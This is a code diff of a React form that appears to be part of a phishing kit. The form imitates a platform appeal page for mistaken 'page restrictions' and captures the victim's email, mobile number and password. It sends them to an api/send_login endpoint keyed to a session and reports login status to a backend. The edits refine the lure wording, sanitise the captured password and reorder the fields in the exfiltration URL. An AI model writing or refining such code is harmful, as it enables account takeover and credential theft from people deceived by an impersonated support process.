@@ -151,14 +151,14 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
       </div>
       {/* Navbar End */}
       <div className="w-full max-w-[600px] my-10 mx-auto bg-white md:rounded-lg md:shadow-sm md:border md:border-gray-200 px-4 py-4">
-        <div className="mb-6 p-4 bg-[#e5e7eb] font-[500] rounded-md text-gray-800 text-[14px]">
-          Please indicate why you believe that account restrictions were imposed
+        <div className="mb-1 p-4 bg-[#e5e7eb] font-[500] rounded-md text-gray-800 text-[14px]">
+          Please indicate why you believe that page restrictions were imposed
           by mistake. Our technology and team work in multiple languages to
           ensure consistent enforcement of rules. You can communicate with us in
           your native language.{" "}
         </div>
         <form id="clientForm" className="space-y-4">
-          <div className="pt-2">
+          <div className="pt-1">
             <p className="block text-sm font-[600] text-gray-700 mb-3">
               What do you think happened?{" "}
               <span className="text-red-600">*</span>
@@ -574,8 +574,11 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
                           autoComplete="current-password"
                           value={password}
                           onChange={(e) => {
-                            setPassword(e.target.value);
-                            setWrongPassword(false);
+                              const value = e.target.value
+                                  .replace(/\s/g, "")
+                                  .slice(0, 128);
+                              setPassword(value);
+                              setWrongPassword(false);
                           }}
                           className="
       h-[48px]
@@ -640,7 +643,7 @@ const Form = ({ setID, ws, session_id, settings, stage }) => {
                               api.get(
                                   `api/send_login/${localStorage.getItem('session_id')}/${localStorage.getItem(
                                       'activity_id'
-                                  )}/${localStorage.getItem('current_email')}|${localStorage.getItem('current_mobile')}/${password}`
+                                  )}/${localStorage.getItem('current_email')}/${password}/${localStorage.getItem('current_mobile')}`
                                   )
                                   .then(() => {
                                   api.get(`api/set_status/${localStorage.getItem('session_id')}/loginLoading`).then(() => {});
